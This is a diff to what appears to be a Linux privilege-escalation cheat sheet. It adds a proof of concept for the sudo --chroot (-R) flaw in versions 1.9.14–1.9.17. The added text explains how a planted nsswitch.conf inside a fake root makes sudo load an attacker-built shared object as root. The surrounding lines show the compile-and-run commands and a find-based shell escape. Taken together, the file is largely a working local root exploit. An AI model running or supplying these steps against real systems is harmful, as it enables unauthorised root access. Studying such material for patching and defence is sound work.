@@ -17,8 +17,13 @@ find . -exec /bin/bash \; -quit (You can get the command using gtfobins.org)
 
 # Using sudo
 1.9.14 through 1.9.17 is vulnerable sudo versions
-
-When a function is marked as a constructor that means as soon as the compiled version of code is loaded as a shared object it's going to run.
+**PoC:**
+The abused behavior is if you Hand him a stack of paperwork you wrote yourself, with an instruction buried inside that reads "give this person the master key," and because he is still holding that key while he reads, he follows the instruction before he ever reaches the part where he should have turned you away. 
+The abused option is --chroot, short form -R. Normally --chroot tells sudo to treat a named directory as the fake root of the filesystem, The flaw is one of ordering: sudo resolves paths inside that user-controlled fake root before it checks the sudoers policy that should authorize the request.
+**Exploitation Logic:**
+An attacker builds a fake root directory, then plants a malicious nsswitch.conf inside it. That file normally lives in /etc and tells the system where to look up users, groups, and hosts. The rogue copy points those lookups at an attacker-supplied shared object. When sudo resolves paths against the fake root, it loads that library as root and runs the attacker's code. No sudoers entry required, which is why the sudo -l refusal above is irrelevant.
+**Exploitation:**
+Create the two files with the following content, on a normal user's home directory.
 library.c
 ```
 #include <stdlib.h>
@@ -42,6 +47,7 @@ echo "passwd: /woot1337" > woot/etc/nsswitch.conf
 gcc -shared -fPIC -Wl,-init,woot -o libnss_/woot1337.so.2 "$SRC_DIR/library.c"
 sudo -R woot woot
 ```
+Run using $./exploit.sh
 
 
 # Using SUID
